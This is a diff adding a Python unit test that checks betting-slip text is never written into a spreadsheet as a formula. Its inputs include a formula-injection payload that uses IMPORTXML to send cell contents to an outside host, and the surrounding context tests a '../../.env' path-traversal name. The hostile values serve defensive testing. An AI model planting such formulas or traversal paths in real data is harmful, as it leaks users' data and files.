@@ -70,6 +70,12 @@ def test_slip_names():
     assert slips.safe_name("../../.env") == ".env" and slips.slip_key("../../.env") is None
 
 
+def test_slip_text_can_never_become_a_spreadsheet_formula():
+    for evil in ['=IMPORTXML("http://example.com/"&A1,"//a") o1.5', "+1.5 Bears", "-3.5 Vikings", "@SUM(1) o2.5"]:
+        changes, skipped = slips.plan_round(make_round(), {"odds": None, "legs": [slip_leg("Billy", evil)]})
+        assert changes == [] and "formula" in skipped[0][1]
+
+
 def test_find_slips_groups_parts_in_order(tmp_path):
     for name in ["Week5_P2.png", "Week5_P1.png", "Week5.2_P1.jpg", "Week12.2_P1.png", "notes.txt"]:
         (tmp_path / name).write_bytes(b"x")
